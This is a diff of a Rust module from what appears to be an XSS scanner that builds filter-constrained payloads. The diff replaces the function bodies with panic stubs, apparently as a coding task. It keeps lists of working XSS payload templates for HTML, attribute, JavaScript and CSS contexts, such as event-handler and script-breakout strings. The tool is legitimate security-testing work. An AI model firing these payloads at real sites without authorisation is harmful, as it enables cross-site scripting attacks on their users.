@@ -22,30 +22,24 @@
 //! catalog and is capped at [`MAX_SYNTHESIZED`]. It augments, never replaces,
 //! the catalog — anything synthesis cannot express still gets the full catalog
 //! behind it.
-
 use crate::parameter_analysis::{DelimiterType, InjectionContext};
-
 /// Upper bound on synthesized payloads returned for a single (context, filter)
 /// pair. Synthesis is meant to be a compact set that runs *before* the full
 /// catalog, so this stays well under the catalog size.
 const MAX_SYNTHESIZED: usize = 48;
-
 /// JavaScript execution primitives, highest-preference first. Gating happens
 /// later via [`FilterProfile::allows_str`], so e.g. the backtick form survives a
 /// filter that strips `(` / `)` while the paren forms are dropped, and the
 /// `confirm`/`print` alternates survive a denylist on the literal `alert`.
 const JS_FUNCS: &[&str] = &["alert(1)", "alert`1`", "confirm(1)"];
-
 /// What a parameter's server-side filter permits.
 struct FilterProfile<'a> {
     invalid: &'a [char],
 }
-
 impl<'a> FilterProfile<'a> {
     fn new(invalid: &'a [char]) -> Self {
-        Self { invalid }
+        panic!("STUB: not implemented");
     }
-
     /// A character is usable unless active probing positively classified it as
     /// filtered. Characters outside [`crate::parameter_analysis::SPECIAL_PROBE_CHARS`]
     /// (letters, digits, space, `&`, `#`, …) are never probed and are always
@@ -53,27 +47,13 @@ impl<'a> FilterProfile<'a> {
     /// always pass.
     #[inline]
     fn allows(&self, c: char) -> bool {
-        !self.invalid.contains(&c)
+        panic!("STUB: not implemented");
     }
-
     /// True when every character of `s` is usable.
     fn allows_str(&self, s: &str) -> bool {
-        s.chars().all(|c| self.allows(c))
+        panic!("STUB: not implemented");
     }
 }
-
-// === Context-specific candidate templates, ordered by descending confidence ===
-//
-// Placeholders, substituted before the filter pass:
-//   {JS}    a JavaScript execution primitive from `JS_FUNCS`
-//   {CLASS} the scan's class DOM marker  (enables [V] via class selector)
-//   {ID}    the scan's id DOM marker     (enables [V] via id selector)
-//
-// These are plain `&str` constants (not `format!` templates), so `{{` is NOT an
-// escape: `${{JS}}` is the six literal characters `$ { { J S } }`, and
-// `replace("{JS}", "alert(1)")` rewrites the inner `{JS}` to yield the template
-// literal interpolation `${alert(1)}`.
-
 /// HTML text / element-content context: a tag must be injected, which needs
 /// `<` and `>`. When those are filtered every candidate here is dropped and the
 /// caller falls back to the catalog (or attribute-context synthesis for values
@@ -89,12 +69,9 @@ const HTML_TEMPLATES: &[&str] = &[
     "<marquee onstart={JS} class={CLASS}>",
     "<video src=x onerror={JS} class={CLASS}>",
     "<script class={CLASS}>{JS}</script>",
-    // Marker-less fallbacks ([R] only): useful when the marker attribute name
-    // itself is what the filter rejects but a bare tag still lands.
     "<svg onload={JS}>",
     "<img src=x onerror={JS}>",
 ];
-
 /// Inside an HTML comment (`<!-- … -->`): close the comment, then inject a tag.
 const HTML_COMMENT_TEMPLATES: &[&str] = &[
     "--><svg onload={JS} class={CLASS}>",
@@ -102,7 +79,6 @@ const HTML_COMMENT_TEMPLATES: &[&str] = &[
     "--!><svg onload={JS} class={CLASS}>",
     "--><svg/onload={JS}/class={CLASS}>",
 ];
-
 /// Single-quoted attribute value. The "stay-in-tag" event-injection shapes need
 /// no `<`/`>`, so they survive angle-stripping filters; the breakout shapes
 /// follow for the common case where angles are allowed.
@@ -117,7 +93,6 @@ const ATTR_SQ_TEMPLATES: &[&str] = &[
     "'><svg/onload={JS}/class={CLASS}>",
     "'><svg onload={JS} id={ID}>",
 ];
-
 /// Double-quoted attribute value (mirror of [`ATTR_SQ_TEMPLATES`]).
 const ATTR_DQ_TEMPLATES: &[&str] = &[
     "\" onmouseover={JS} class={CLASS} x=\"",
@@ -130,7 +105,6 @@ const ATTR_DQ_TEMPLATES: &[&str] = &[
     "\"><svg/onload={JS}/class={CLASS}>",
     "\"><svg onload={JS} id={ID}>",
 ];
-
 /// Unquoted attribute value: a space starts a new attribute on the same tag, or
 /// `>` closes the tag and a fresh tag follows.
 const ATTR_UNQUOTED_TEMPLATES: &[&str] = &[
@@ -141,11 +115,9 @@ const ATTR_UNQUOTED_TEMPLATES: &[&str] = &[
     "><svg onload={JS} class={CLASS}>",
     "><img src=x onerror={JS} class={CLASS}>",
 ];
-
 /// URL-bearing attribute value (`href` / `src` / …): the protocol itself
 /// executes, no quote breakout required.
 const ATTR_URL_TEMPLATES: &[&str] = &["javascript:{JS}", "javascript:{JS}//"];
-
 /// Single-quoted JavaScript string literal.
 const JS_SQ_TEMPLATES: &[&str] = &[
     "';{JS}//",
@@ -155,7 +127,6 @@ const JS_SQ_TEMPLATES: &[&str] = &[
     "'}};{JS};'",
     "</script><svg onload={JS} class={CLASS}>",
 ];
-
 /// Double-quoted JavaScript string literal (mirror of [`JS_SQ_TEMPLATES`]).
 const JS_DQ_TEMPLATES: &[&str] = &[
     "\";{JS}//",
@@ -165,7 +136,6 @@ const JS_DQ_TEMPLATES: &[&str] = &[
     "\"}};{JS};\"",
     "</script><svg onload={JS} class={CLASS}>",
 ];
-
 /// JavaScript template literal (backtick string): `${expr}` evaluates without
 /// escaping the surrounding backtick. `${{JS}}` → `${…}` (see header note).
 const JS_BACKTICK_TEMPLATES: &[&str] = &[
@@ -174,7 +144,6 @@ const JS_BACKTICK_TEMPLATES: &[&str] = &[
     "`-{JS}-`",
     "</script><svg onload={JS} class={CLASS}>",
 ];
-
 /// Inside a JavaScript block comment.
 const JS_COMMENT_TEMPLATES: &[&str] = &[
     "*/{JS}/*",
@@ -182,7 +151,6 @@ const JS_COMMENT_TEMPLATES: &[&str] = &[
     "\n{JS}\n",
     "</script><svg onload={JS} class={CLASS}>",
 ];
-
 /// Raw JavaScript context (e.g. `var x = INJECT;`): no string to break out of.
 const JS_RAW_TEMPLATES: &[&str] = &[
     "{JS}",
@@ -190,60 +158,27 @@ const JS_RAW_TEMPLATES: &[&str] = &[
     ";{JS}//",
     "</script><svg onload={JS} class={CLASS}>",
 ];
-
 /// CSS context with no string delimiter (`<style>…INJECT…</style>`).
 const CSS_PLAIN_TEMPLATES: &[&str] = &[
     "</style><svg onload={JS} class={CLASS}>",
     "</style><img src=x onerror={JS} class={CLASS}>",
     "}</style><svg onload={JS} class={CLASS}>",
 ];
-
 /// CSS context inside a single-quoted value.
 const CSS_SQ_TEMPLATES: &[&str] = &[
     "');}</style><svg onload={JS} class={CLASS}>",
     "</style><svg onload={JS} class={CLASS}>",
 ];
-
 /// CSS context inside a double-quoted value.
 const CSS_DQ_TEMPLATES: &[&str] = &[
     "\");}</style><svg onload={JS} class={CLASS}>",
     "</style><svg onload={JS} class={CLASS}>",
 ];
-
 /// Pick the candidate template set for `context`, ordered by descending
 /// confidence.
 fn templates_for(context: &InjectionContext) -> Vec<&'static str> {
-    match context {
-        InjectionContext::Html(Some(DelimiterType::Comment)) => HTML_COMMENT_TEMPLATES.to_vec(),
-        InjectionContext::Html(_) => HTML_TEMPLATES.to_vec(),
-        InjectionContext::Attribute(delim) | InjectionContext::AttributeUrl(delim) => {
-            let mut t: Vec<&'static str> = match delim {
-                Some(DelimiterType::SingleQuote) => ATTR_SQ_TEMPLATES.to_vec(),
-                Some(DelimiterType::DoubleQuote) => ATTR_DQ_TEMPLATES.to_vec(),
-                // Backtick / Comment delimiters aren't meaningful for HTML
-                // attribute values; treat them as unquoted.
-                _ => ATTR_UNQUOTED_TEMPLATES.to_vec(),
-            };
-            if matches!(context, InjectionContext::AttributeUrl(_)) {
-                t.extend_from_slice(ATTR_URL_TEMPLATES);
-            }
-            t
-        }
-        InjectionContext::Javascript(delim) => match delim {
-            Some(DelimiterType::SingleQuote) => JS_SQ_TEMPLATES.to_vec(),
-            Some(DelimiterType::DoubleQuote) => JS_DQ_TEMPLATES.to_vec(),
-            Some(DelimiterType::Backtick) => JS_BACKTICK_TEMPLATES.to_vec(),
-            Some(DelimiterType::Comment) => JS_COMMENT_TEMPLATES.to_vec(),
-            None => JS_RAW_TEMPLATES.to_vec(),
-        },
-        InjectionContext::Css(delim) => match delim {
-            Some(DelimiterType::SingleQuote) => CSS_SQ_TEMPLATES.to_vec(),
-            Some(DelimiterType::DoubleQuote) => CSS_DQ_TEMPLATES.to_vec(),
-            _ => CSS_PLAIN_TEMPLATES.to_vec(),
-        },
-    }
+    panic!("STUB: not implemented");
 }
-
 /// Construct filter-constrained payloads for `context` given the characters the
 /// parameter's filter blocks (`invalid_specials`) and allows (`valid_specials`).
 ///
@@ -277,92 +212,7 @@ pub fn synthesize_payloads(
     escaped_specials: &[char],
     observed_js_breakout: Option<&str>,
 ) -> Vec<String> {
-    // `valid_specials` is accepted for symmetry with `generate_adaptive_payloads`
-    // and forward use (e.g. confidence weighting); gating is expressed purely as
-    // "not known-blocked" so that non-probed characters stay usable.
-    let _ = valid_specials;
-
-    let profile = FilterProfile::new(invalid_specials);
-    let class = crate::scanning::markers::class_marker();
-    let id = crate::scanning::markers::id_marker();
-
-    // Candidate templates, highest-confidence first.
-    let mut templates: Vec<String> = Vec::new();
-    // Issue #1073: for a reflection inside a JS string, lead with nested-closer
-    // breakouts (`"]});…`) that escape the open string and any unbalanced
-    // `([{` so sinks the bare quote-close cannot reach are still executed.
-    // `observed_js_breakout` (when present) is the closer computed from the
-    // *real* script prefix at this exact site — the per-parameter carrier
-    // follow-up — and is emitted first. The fixed depth-0–3 catalog
-    // (`breakout_templates`) always follows as a fallback for sites without an
-    // observed prefix, so coverage is strictly additive and the two dedupe when
-    // they coincide. Every breakout is gated by `allows_str` below like any
-    // other template.
-    if let InjectionContext::Javascript(delim) = context {
-        let quote = match delim {
-            Some(DelimiterType::SingleQuote) => Some('\''),
-            Some(DelimiterType::DoubleQuote) => Some('"'),
-            Some(DelimiterType::Backtick) => Some('`'),
-            Some(DelimiterType::Comment) | None => None,
-        };
-        // Issue #1073 follow-up: lead with the breakout computed from the real
-        // observed script prefix at this exact site, so nesting the fixed shells
-        // don't cover is still escaped. Emitted before the catalog (highest
-        // confidence) and deduped against it. When the delimiter is one the
-        // server backslash-escapes (#1072), prepend a `\` like the escaped
-        // catalog set, so the server's own escaping turns our quote into a real
-        // string break (`\"]});…` → `\\"]});…` → literal `\` + closing quote).
-        if let Some(closer) = observed_js_breakout {
-            let escaped = quote.is_some_and(|q| escaped_specials.contains(&q));
-            let lead = if escaped { "\\" } else { "" };
-            templates.push(format!("{lead}{closer};{{JS}}//"));
-        }
-        if let Some(q) = quote {
-            // Issue #1072: when the server backslash-escapes this delimiter the
-            // raw nested breakout is *inert* (`"]});…` → `\"]});…`), so emit the
-            // backslash-prefixed nested breakouts instead — the server's escaping
-            // converts those into a real string break (`\";…` → `\\";…` → literal
-            // `\` + closing quote). Emitting one set (not both raw+escaped) keeps
-            // the synthesis cap free for the marker-carrying `</script>` template
-            // (which works under escaping regardless). The static `JS_*_TEMPLATES`
-            // below still provide the depth-0 forms. A non-escaping delimiter
-            // keeps the raw nested set.
-            if escaped_specials.contains(&q) {
-                templates.extend(crate::payload::js_breakout::escaped_breakout_templates(q));
-            } else {
-                templates.extend(crate::payload::js_breakout::breakout_templates(q));
-            }
-        }
-    }
-    templates.extend(templates_for(context).into_iter().map(String::from));
-
-    let mut out: Vec<String> = Vec::new();
-    let mut seen: std::collections::HashSet<String> = std::collections::HashSet::new();
-
-    'outer: for template in &templates {
-        for func in JS_FUNCS {
-            let payload = template
-                .replace("{JS}", func)
-                .replace("{CLASS}", class)
-                .replace("{ID}", id);
-
-            // Filter-constraint guarantee: never emit a payload that uses a
-            // character the server's filter strips. This single check is what
-            // makes the output "constrained" — construction above is optimistic.
-            // (A template carrying no `{JS}` would produce the same string for
-            // every `func`; `seen` collapses those duplicates, so no special
-            // casing is needed.)
-            if profile.allows_str(&payload) && seen.insert(payload.clone()) {
-                out.push(payload);
-                if out.len() >= MAX_SYNTHESIZED {
-                    break 'outer;
-                }
-            }
-        }
-    }
-
-    out
+    panic!("STUB: not implemented");
 }
-
 #[cfg(test)]
 mod tests;
